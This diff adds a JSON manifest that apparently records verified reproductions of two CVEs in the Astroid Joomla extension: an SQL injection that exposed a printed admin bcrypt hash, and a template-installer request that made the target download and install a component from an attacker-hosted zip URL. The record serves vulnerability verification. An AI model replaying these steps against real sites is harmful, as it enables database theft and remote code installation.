@@ -1,0 +1,43 @@
+{
+  "schema": 1,
+  "software": "Astroid Template Framework (Joomla extension)",
+  "version": "3.6.3",
+  "image": {
+    "tag": "astroid:3.6.3",
+    "digest": "sha256:35919400845191c5bf969514b1024fbb6f51ea0133f6c3fed0d3504da007b7b6",
+    "role": "repro",
+    "tar_sha256": "df7020b1f07dad12c100d65b08fca9daad812b64507d60cdb9fd6f5319a9a4dd",
+    "tar_bytes": 1138514432
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-154612",
+      "title": "SQL injection in Astroid Dynamic Content (Joomla extension), reached through a mod_astroid_layout module layout saved without the manage-templates permission",
+      "verdict": "PASS",
+      "evidence": "as moduleedit (com_templates 403) saved mod_astroid_layout via com_modules module.save with dynamic-content alias injection; GET / rendered the Joomla admin bcrypt hash $2y$10$GWbHdJowf2qK8XQ7UWTe9uHisWOPh7svIn4csQmkqdhYvUe4e3vXm; patched 4.0.0 stored no layout and leaked nothing",
+      "poc": "poc/cve-2026-154612.py",
+      "report": "REPORT-CVE-2026-154612.md",
+      "verified_on": "sha256:35919400845191c5bf969514b1024fbb6f51ea0133f6c3fed0d3504da007b7b6",
+      "verified_at": "2026-12-22T21:15:35Z",
+      "nonce": "RV-e73892cc9732ba76700e4408",
+      "pcap": "evidence/CVE-2026-154612.pcap",
+      "pcap_sha256": "761698edd7d5b73e758b560b9e03c3d50205a82f232e48af7a5cbd95dda52c5f",
+      "pcap_packets": 263
+    },
+    {
+      "id": "CVE-2026-154611",
+      "title": "Arbitrary extension installation through the Astroid template installer (com_ajax astroid=installTemplate) by a backend user with only manage-templates permission",
+      "verdict": "PASS",
+      "evidence": "as tplmgr (com_installer 403, com_templates 200) POST com_ajax&astroid=installTemplate with url=http://172.17.0.1:39723/com_astroidpoc.zip answered status=success; the target downloaded the attacker zip and the installed component /components/com_astroidpoc/astroidpoc.php echoed the nonce; patched 4.0.0 refused and installed nothing",
+      "poc": "poc/cve-2026-154611.py",
+      "report": "REPORT-CVE-2026-154611.md",
+      "verified_on": "sha256:35919400845191c5bf969514b1024fbb6f51ea0133f6c3fed0d3504da007b7b6",
+      "verified_at": "2026-12-22T21:17:25Z",
+      "nonce": "RV-3959df91d2bf93c573d9dc1b",
+      "pcap": "evidence/CVE-2026-154611.pcap",
+      "pcap_sha256": "dc6a38cc675e9208922eee5e0ca6d596e020b685b9d202173ebab4a21de57f16",
+      "pcap_packets": 206,
+      "discovered_from": "CVE-2026-154612"
+    }
+  ]
+}
